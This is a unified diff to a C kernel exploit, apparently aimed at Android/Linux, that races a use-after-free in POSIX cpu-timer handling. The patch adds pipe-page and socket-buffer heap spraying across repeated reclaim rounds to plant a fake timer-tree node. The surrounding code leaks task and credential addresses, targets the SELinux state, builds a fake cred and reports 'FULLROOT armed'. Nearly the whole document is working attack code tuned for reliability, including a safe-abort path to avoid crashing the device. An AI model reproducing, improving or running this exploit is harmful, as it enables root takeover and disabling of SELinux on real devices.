@@ -233,6 +233,18 @@ static unsigned char pat[8192];
 #define MAXPAIR 20000
 static int sv[MAXPAIR][2]; static int nsv=0; static long ppages=0;
 static int g_pairs=8192,g_delay=0,g_mode=0,g_att=3,g_reps=1,g_churn=0,g_chwait=500;
+/* Success-rate v2 knobs.  The pipe engine takes whole 8 KiB order-1 pages back
+   as two order-0 pages, so the fake node can live anywhere in the page, and
+   the rounds re-try while the RCU free is still pending. */
+static int g_reclaim=0;      /* 0 = skb spray (default, measured best), 1 = pipe pages */
+static int g_rounds=32;      /* reclaim rounds per attempt */
+static int g_pipes=1024;     /* pipes per round (2 pages each, pipe mode only) */
+static int g_roundms=80;     /* wait between rounds */
+static int g_abort_hold=1;   /* 1 = SAFE_ABORT holds the zombie, never reaps */
+static int g_trc=0;          /* trace free_slab over churn+reclaim rounds (diagnostic) */
+static int g_rotate=1;       /* rotate the reclaim allocations across CPUs */
+static int g_churn_round=1500; /* timers created/deleted inside each reclaim round */
+static int g_force_pipe=0;   /* this attempt's node is beyond the skb window -> pipe pages */
 #define FSMAX 200000
 static unsigned long long g_fs[FSMAX];static int g_nfs=0;
 static unsigned long long g_fakekva;
@@ -277,7 +289,28 @@ static void spray_cpus(int base,int cnt){
   if(pthread_create(&th[c],0,spray_thread,(void*)(long)c)!=0)th[c]=0;}
  for(int c=0;c<nc;c++)if(th[c])pthread_join(th[c],0);}
 static void spray_one(void){for(int i=0;i<nsv;i++){ssize_t w=send(sv[i][0],pat,7872,MSG_DONTWAIT);if(w==7872)__sync_fetch_and_add(&ppages,1);}}
-static void close_skb(void){for(int i=0;i<nsv;i++){close(sv[i][0]);close(sv[i][1]);}nsv=0;ppages=0;}
+static void pipe_close_all(void);
+static void close_skb(void){for(int i=0;i<nsv;i++){close(sv[i][0]);close(sv[i][1]);}nsv=0;ppages=0;pipe_close_all();}
+/* ---------- pipe-page reclaim: full 8 KiB coverage from two order-0 pages ---------- */
+#define PMAX 4096
+static int psv[PMAX][2];
+static int npipes=0;
+static unsigned long long ppipe_pages=0;
+static int pipe_spray(int n){
+  npipes=0;ppipe_pages=0;
+  for(int i=0;i<n&&i<PMAX;i++){
+    int fds[2];
+    if(pipe(fds)!=0){printf("pipe fail e=%d\n",errno);break;}
+    ssize_t w=write(fds[1],pat,8192);
+    if(w!=(ssize_t)8192){close(fds[0]);close(fds[1]);printf("pipe short w=%zd e=%d\n",w,errno);break;}
+    psv[npipes][0]=fds[0];psv[npipes][1]=fds[1];npipes++;ppipe_pages+=2;
+  }
+  return npipes;
+}
+static void pipe_close_all(void){
+  for(int i=0;i<npipes;i++){close(psv[i][0]);close(psv[i][1]);}
+  npipes=0;ppipe_pages=0;
+}
 static int detect_hit(void){
   unsigned long long ad[8],vv[8];int n=0;
   ad[n++]=MARK;ad[n++]=PAGE+off+0xe0;ad[n++]=PAGE+off+0xf0;
@@ -303,10 +336,25 @@ static int slab_named(const char*name){
   }
   fclose(f);return res;
 }
+static void sdlog(const char *fmt, ...);
 static void benign_cleanup(pid_t pid,int zombie){
   if(zombie){printf("benign reap\n");fflush(stdout);waitpid(pid,0,0);}
   kill(-pid,SIGKILL);kill(pid,SIGKILL);msleep(80);
   while(waitpid(-1,0,WNOHANG)>0){}
+}
+/* Never call release_task() on a task whose timer tree may still reference a
+   page we do not own: that is the 2026-11-16 panic path.  Keep the process as
+   the live parent of the zombie and sleep; the app shows "reboot required". */
+static void safe_abort(const char*reason,pid_t pid,int zombie){
+  printf("SAFE_ABORT reason=%s zombie=%d reboot_required=1\n",reason,zombie);fflush(stdout);
+  sdlog("SAFE_ABORT %s\n",reason);
+  {int fd=open("/data/local/tmp/o3p_safe_abort",O_WRONLY|O_CREAT|O_TRUNC,0600);
+   if(fd>=0){char b[160];int n=snprintf(b,sizeof b,"reason=%s zombie=%d pid=%d\n",reason,zombie,(int)pid);
+     if(n>0)write(fd,b,(size_t)n);close(fd);}}
+  if(!g_abort_hold){benign_cleanup(pid,zombie);return;}
+  if(!zombie)printf("SAFE_ABORT_HOLD pid=%d child_not_zombie_yet\n",(int)pid);
+  fflush(stdout);
+  for(;;)msleep(1000);
 }
 static void unpin0(void){cpu_set_t cs;CPU_ZERO(&cs);for(int i=0;i<16;i++)CPU_SET(i,&cs);sched_setaffinity(0,sizeof cs,&cs);}
 static pid_t g_me;
@@ -465,6 +513,19 @@ static int do_attempt(int att, pid_t *outpid){
  printf("A=0x%llx TASK=0x%llx PTASK=0x%llx etid=%d\n",A,TASK,PTASK,etid);fflush(stdout);
  PAGE=A&~0x1fffULL;off=A&0x1fffULL;N=A+0xe0;
  int k=(int)(off/0x180);
+ /* The reap only performs the write when the stale node is still linked in the
+    dead task's cputimer queue.  Check that *before* churning the slab caches;
+    an already-empty queue means this race produced no dangling link and the
+    reap is provably safe. */
+ {unsigned long long pa[2],pv[2];pa[0]=TASK+0x8a0;pa[1]=TASK+0x8a8;
+  int pg=read_addrs(pa,pv,2);
+  if(pg>0){printf("PRECHECK rb_node=0x%llx next=0x%llx N=0x%llx\n",pv[0],pv[1],N);fflush(stdout);
+    if(pv[0]==0ULL&&pv[1]==0ULL){printf("PRECHECK QUEUE_EMPTY safe_retry\n");fflush(stdout);
+      benign_cleanup(pid,zombie);return 1;}
+    if(pv[1]!=N){printf("VERDICT NO_STALE_LINK_EARLY next=0x%llx N=0x%llx\n",pv[1],N);fflush(stdout);
+      safe_abort("NO_STALE_LINK_EARLY",pid,zombie);return 1;}
+  } else printf("PRECHECK read got=%d\n",pg);
+  fflush(stdout);}
  printf("PAGE=0x%llx off=0x%llx k=%d N=0x%llx\n",PAGE,off,k,N); if(!g_cred){
   unsigned long long ad2[12],vv2[12];int g2=0;
   ad2[0]=PTASK+0x908;g2=read_addrs(ad2,vv2,1);
@@ -481,15 +542,20 @@ static int do_attempt(int att, pid_t *outpid){
   } else {printf("CRED_LEAK_FAIL g=%d\n",g2);fflush(stdout);}
  }
 
- if(!g_fakekva){printf("VERDICT NO_FAKEPAGE\n");benign_cleanup(pid,zombie);return 1;}
- if(k>19||off+0x110ULL>0x1ec0ULL){printf("VERDICT BAD_OFFSET\n");benign_cleanup(pid,zombie);return 1;}
+ if(!g_fakekva){printf("VERDICT NO_FAKEPAGE\n");fflush(stdout);safe_abort("NO_FAKEPAGE",pid,zombie);return 1;}
+ { g_force_pipe=0; if(off>0x1ef0ULL){printf("VERDICT BAD_OFFSET off=0x%llx k=%d\n",off,k);fflush(stdout);
+    safe_abort("BAD_OFFSET",pid,zombie);return 1;}
+   if(!g_reclaim && (k>19||off+0x110ULL>0x1ec0ULL)){
+     printf("BAD_OFFSET_REPAIR off=0x%llx k=%d -> pipe coverage\n",off,k);fflush(stdout);
+     g_force_pipe=1;} }
   {int nv=0,nld=0;unsigned long long spv=sp_of(PAGE);
    char*seen=malloc(LEAKMAX);memset(seen,0,LEAKMAX);
    for(int i=0;i<g_nfs;i++){unsigned long long sp=g_fs[i];if(sp==spv)nv++;
      for(int j=0;j<g_nleak&&j<LEAKMAX;j++){if(!seen[j]&&sp_of(g_leak[j])==sp){seen[j]=1;nld++;break;}}}
    free(seen);
    printf("W1FS fs=%d victim=%d leakpages=%d nleak=%d\n",g_nfs,nv,nld,g_nleak);fflush(stdout);}
-   if(g_churn>0){
+   if(g_trc){trunc_trace();wf(TR"/tracing_on","1\n");}
+ if(g_churn>0){
    pin(0);
    printf("CHURN start slabs=%d n=%d\n",slab_slabs(),g_churn);fflush(stdout);
    timer_t *chtt=(timer_t*)malloc(sizeof(timer_t)*(size_t)g_churn);
@@ -505,23 +571,25 @@ static int do_attempt(int att, pid_t *outpid){
  }
   mk=0x1a00ULL;MARK=PAGE+mk;
   if(d3_mode()&&g_stage==0){
-    if(!g_un){printf("VERDICT NO_SLIDE\n");benign_cleanup(pid,zombie);return 1;}
+    if(!g_un){printf("VERDICT NO_SLIDE\n");fflush(stdout);safe_abort("NO_SLIDE",pid,zombie);return 1;}
     g_sel=selinux_state_static()+(g_un-INIT_USER_NS_STATIC);
-    if(d3_setup()){printf("VERDICT D3_SETUP\n");benign_cleanup(pid,zombie);return 1;}
+    if(d3_setup()){printf("VERDICT D3_SETUP\n");fflush(stdout);safe_abort("D3_SETUP",pid,zombie);return 1;}
     S=d3_S[0];
-  } else { if(g_selmode&&g_stage==0){ if(!g_un){printf("VERDICT NO_SLIDE\n");benign_cleanup(pid,zombie);return 1;} g_sel=selinux_state_static()+(g_un-INIT_USER_NS_STATIC); S=selzero_mode()?(g_sel-7ULL):g_sel; } else S=PTASK+0x908; }
+  } else { if(g_selmode&&g_stage==0){ if(!g_un){printf("VERDICT NO_SLIDE\n");fflush(stdout);safe_abort("NO_SLIDE",pid,zombie);return 1;} g_sel=selinux_state_static()+(g_un-INIT_USER_NS_STATIC); S=selzero_mode()?(g_sel-7ULL):g_sel; } else S=PTASK+0x908; }
 printf("FAKEPAGE kva=0x%llx MARK=0x%llx S=0x%llx stage=%d\n",g_fakekva,MARK,S,g_stage);fflush(stdout);
  sdlog("FAKEPAGE S=0x%llx\n",S);
  fill_fake_cred(N);
  if(d3_mode()&&g_stage==0)d3_build();else build_pattern();
  sdlog("PAT built\n");
   int hit=0;
+  unsigned long long pages_used=0;
   printf("km8k_before=%d posix_before=%d\n",slab_named("kmalloc-8k"),slab_named("posix_timers_cache"));fflush(stdout);
   printf("DBG3 leaks=%d delay=%d mode=%d pairs=%d\n",g_nleak,g_delay,g_mode,g_pairs);fflush(stdout);
+  del_ev("o3p","al");del_ev("o3p","fs");
   probe_on_r("o3p","al","__alloc_frozen_pages_noprof page=$retval:x64");
   printf("cpu_before=%d\n",sched_getcpu());fflush(stdout);
   probe_on("o3p","fs","free_slab cache=%x0:x64 slab=%x1:x64");
-  {trunc_trace();wf(TR"/tracing_on","1\n");msleep(g_delay);wf(TR"/tracing_on","0\n");
+  if(!g_trc){trunc_trace();wf(TR"/tracing_on","1\n");msleep(g_delay);wf(TR"/tracing_on","0\n");
    size_t tf=read_trace(tbuf,48u<<20);
    {char*s3=0;int nfs=0,nl=0,nv=0;unsigned long long spv0=sp_of(PAGE);
     char *seen=malloc(LEAKMAX);memset(seen,0,LEAKMAX);
@@ -535,45 +603,58 @@ printf("FAKEPAGE kva=0x%llx MARK=0x%llx S=0x%llx stage=%d\n",g_fakekva,MARK,S,g_
     free(seen);}
   }
   {printf("cpu_after=%d\n",sched_getcpu());fflush(stdout);
-   g_nalloc=0;
-   trunc_trace();wf(TR"/tracing_on","1\n");
-   for(int rp=0;rp<g_reps;rp++){if(g_mode==0)spray_one();else spray_cpus(0,nsv);}
-   wf(TR"/tracing_on","0\n");
-   size_t tl=read_trace(tbuf,48u<<20);
-   {char*s2=0;for(char*line=strtok_r(tbuf,"\n",&s2);line;line=strtok_r(NULL,"\n",&s2)){
-      int tid=0;char comm[32];
-      if(parse_tid_comm(line,&tid,comm,sizeof comm)<0)continue;
-      if(strncmp(comm,"yt2-parent",10))continue;
-      if(strstr(line," al: (")){unsigned long long v=field_u64(line,"page=");if(v&&g_nalloc<ALMAX)g_alloc[g_nalloc++]=v;}
-   }}
-   printf("BURST sent=%d alloc=%d bytes=%zu\n",nsv,g_nalloc,tl);fflush(stdout);
-   sdlog("SPRAY sent=%d alloc=%d\n",nsv,g_nalloc);
-   hit=(d3_mode()&&g_stage==0)?detect_d3():detect_hit();
-   sdlog("DETECT hit=%d\n",hit);
-   {int lim=g_nleak<512?g_nleak:512;int vm=0,lm=0;unsigned long long spv=sp_of(A);
-    for(int j=0;j<g_nalloc;j++){
-      if(g_alloc[j]==spv)vm++;
-      for(int i=0;i<lim;i++){if(g_alloc[j]==sp_of(g_leak[i])){lm++;break;}}
-    }
-    printf("ALLOCSTAT ours=%d victim_match=%d leak_match=%d leak_sample=%d\n",g_nalloc,vm,lm,lim);fflush(stdout);}
+   int pipe_mode=(g_reclaim||g_force_pipe)&&!d3_mode();
+   int rounds_done=0;
+   long ncpu=sysconf(_SC_NPROCESSORS_ONLN);if(ncpu<1)ncpu=1;
+   for(int rd=0;rd<g_rounds&&!hit;rd++){
+     rounds_done=rd+1;
+     if(g_rotate)pin((int)(rd%ncpu));
+     if(g_churn_round>0){
+       timer_t *ct=(timer_t*)malloc(sizeof(timer_t)*(size_t)g_churn_round);
+       if(ct){struct sigevent se;memset(&se,0,sizeof se);se.sigev_notify=SIGEV_NONE;int cn=0;
+         for(int ci=0;ci<g_churn_round;ci++){if(timer_create(CLOCK_MONOTONIC,&se,&ct[ci])==0)cn++;}
+         for(int ci=0;ci<cn;ci++)timer_delete(ct[ci]);
+         free(ct);}
+     }
+     if(pipe_mode){pipe_spray(g_pipes);pages_used+=ppipe_pages;}
+     else {g_nalloc=0;for(int rp=0;rp<g_reps;rp++){if(g_mode==0)spray_one();else spray_cpus(0,nsv);}pages_used+=ppages;}
+     hit=(d3_mode()&&g_stage==0)?detect_d3():detect_hit();
+     printf("RECLAIM round=%d hit=%d pipe=%d pages=%llu\n",rd,hit,pipe_mode,pages_used);fflush(stdout);
+     sdlog("ROUND %d hit=%d pipe=%d\n",rd,hit,pipe_mode);
+     if(hit)break;
+     if(pipe_mode)pipe_close_all();
+     else {close_skb();if(g_pairs>0){int np2=precreate_pairs(g_pairs);(void)np2;}}
+     if(rd+1<g_rounds)msleep(g_roundms);
+   }
+   printf("RECLAIM done hit=%d rounds=%d pages=%llu\n",hit,rounds_done,pages_used);fflush(stdout);
+   sdlog("RECLAIM done hit=%d rounds=%d\n",hit,rounds_done);
+   if(g_trc){wf(TR"/tracing_on","0\n");
+     size_t tf2=read_trace(tbuf,48u<<20);
+     {char*s4=0;int nfs=0,nv=0;unsigned long long spv3=sp_of(PAGE);
+      for(char*line=strtok_r(tbuf,"\n",&s4);line;line=strtok_r(NULL,"\n",&s4)){
+        if(strstr(line," fs: (")){unsigned long long sp=field_u64(line,"slab=");if(!sp)continue;nfs++;
+          if(sp==spv3)nv++;}}
+      printf("FREESLAB_ALL nfs=%d victim_fs=%d bytes=%zu\n",nfs,nv,tf2);fflush(stdout);}
+   }
   }
+  pin(0);
   printf("km8k_after=%d posix_after=%d\n",slab_named("kmalloc-8k"),slab_named("posix_timers_cache"));fflush(stdout);
-  int hit2=hit;(void)hit2;
-  if(hit)printf("HIT pages=%ld\n",ppages);
-  else printf("miss pages=%ld\n",ppages);fflush(stdout);
-  sdlog("HITMISS hit=%d pages=%ld\n",hit,ppages);
  { unsigned long long ad[3],vv[3];int n=0;ad[n++]=TASK+0x8a0;ad[n++]=TASK+0x8a8;ad[n++]=A+0x100;
    int g=read_addrs(ad,vv,n);
    if(g>0){printf("post rb_node=0x%llx next=0x%llx n100=0x%llx\n",vv[0],vv[1],vv[2]);
-     if(vv[1]!=N){printf("VERDICT NO_STALE_LINK\n");benign_cleanup(pid,zombie);return 1;}}
+     if(vv[1]!=N){
+       printf("VERDICT NO_STALE_LINK rb=0x%llx next=0x%llx N=0x%llx\n",vv[0],vv[1],N);fflush(stdout);
+       if(vv[0]==0ULL&&vv[1]==0ULL){printf("QUEUE_EMPTY safe_retry\n");fflush(stdout);benign_cleanup(pid,zombie);}
+       else safe_abort("NO_STALE_LINK",pid,zombie);
+       return 1;}}
    else printf("post read got=%d\n",g); }
   { unsigned long long ad[10],vv[10];int n=0;
     ad[n++]=PAGE;ad[n++]=PAGE+0x100;ad[n++]=PAGE+0x400;ad[n++]=PAGE+0x800;ad[n++]=PAGE+0x1000;ad[n++]=PAGE+0x1800;ad[n++]=PAGE+0x1a00;ad[n++]=PAGE+0x1c00;ad[n++]=A;ad[n++]=A+0x38;
     int g=read_addrs(ad,vv,n);printf("page dump got=%d\n",g);
     if(g>0)for(int k=0;k<n;k++)printf("  D[%d] +0x%llx = 0x%llx\n",k,ad[k]-PAGE,vv[k]);
     printf("SP=0x%llx\n",(0xfffffffec0000000ULL+(((PAGE-0xffffff8000000000ULL)>>12)*0x40ULL)));fflush(stdout);}
- if(!hit){printf("VERDICT NO_RECLAIM\n");benign_cleanup(pid,zombie);return 1;}
- printf("FAKE_TREE_ARMED att=%d pages=%ld\n",att,ppages);fflush(stdout);
+ if(!hit){printf("VERDICT NO_RECLAIM\n");fflush(stdout);safe_abort("NO_RECLAIM",pid,zombie);return 1;}
+ printf("FAKE_TREE_ARMED att=%d pages=%llu\n",att,pages_used);fflush(stdout);
  sdlog("ARMED att=%d\n",att);
  *outpid=pid;return 0;
 }
@@ -1589,6 +1670,20 @@ int main(int argc,char**argv){
  if(argc>6)g_reps=atoi(argv[6]);
  if(argc>7)g_churn=atoi(argv[7]);
  if(argc>8)g_chwait=atoi(argv[8]);
+ {const char*e;
+  e=getenv("O3P_RECLAIM");if(e)g_reclaim=(e[0]=='0'||!strncmp(e,"skb",3))?0:1;
+  e=getenv("O3P_ROUNDS");if(e)g_rounds=atoi(e);
+  e=getenv("O3P_PIPES");if(e)g_pipes=atoi(e);
+  e=getenv("O3P_ROUNDMS");if(e)g_roundms=atoi(e);
+  if(getenv("O3P_LEGACY_REAP"))g_abort_hold=0;
+  if(getenv("O3P_TRACE_RECLAIM"))g_trc=1;
+  if(getenv("O3P_NO_ROTATE"))g_rotate=0;
+  e=getenv("O3P_CHURN_ROUND");if(e)g_churn_round=atoi(e);
+  if(g_churn_round<0)g_churn_round=0;if(g_churn_round>6000)g_churn_round=6000;
+  if(g_rounds<1)g_rounds=1;if(g_rounds>64)g_rounds=64;
+  if(g_pipes<1)g_pipes=1;if(g_pipes>PMAX)g_pipes=PMAX;
+  if(g_roundms<0)g_roundms=0;if(g_roundms>2000)g_roundms=2000;
+ }
  if(NFILL<1)NFILL=1;if(NFILL>NFILL_MAX)NFILL=NFILL_MAX;
   if(getenv("O3P_NOSEL"))g_selmode=0;g_ntg=g_selmode?2:1;if(d3_mode())g_ntg=1;
  setvbuf(stdout,0,_IONBF,0);
@@ -1600,7 +1695,7 @@ int main(int argc,char**argv){
  prctl(PR_SET_CHILD_SUBREAPER,1,0,0,0);
  pin(0);
  printf("== cleanup old probes\n");fflush(stdout);
- del_ev("o3p","tm");del_ev("o3p","x");del_ev("o3p","fr");del_ev("o3p","ei");del_ev("o3p","rl");del_ev("o3p","td");del_ev("o3p","pe");del_ev("o3p","ds");del_ev("o3p","al");del_ev("o3pp","rb");del_ev("t2r","r");
+ del_ev("o3p","tm");del_ev("o3p","x");del_ev("o3p","fr");del_ev("o3p","ei");del_ev("o3p","rl");del_ev("o3p","td");del_ev("o3p","pe");del_ev("o3p","ds");del_ev("o3p","al");del_ev("o3p","fs");del_ev("o3pp","rb");del_ev("t2r","r");
  wf(TR"/buffer_size_kb","32768\n");
  printf("== add probes\n");fflush(stdout);
  probe_on("o3p","tm","do_timer_create+0x68 a0=%x0:x64");
@@ -1627,7 +1722,7 @@ int main(int argc,char**argv){
  }
  printf("FULLROOT armed=%d fakekva=0x%llx\n",g_armed,g_fakekva);fflush(stdout);
 printf("== cleanup\n");fflush(stdout);
- del_ev("o3p","tm");del_ev("o3p","x");del_ev("o3p","fr");del_ev("o3p","ei");del_ev("o3p","rl");del_ev("o3p","td");del_ev("o3p","pe");del_ev("o3p","ds");del_ev("o3p","al");del_ev("o3pp","rb");del_ev("t2r","r");
+ del_ev("o3p","tm");del_ev("o3p","x");del_ev("o3p","fr");del_ev("o3p","ei");del_ev("o3p","rl");del_ev("o3p","td");del_ev("o3p","pe");del_ev("o3p","ds");del_ev("o3p","al");del_ev("o3p","fs");del_ev("o3pp","rb");del_ev("t2r","r");
  wf(TR"/tracing_on","0\n");
  while(waitpid(-1,0,WNOHANG)>0){}
  printf("done\n");
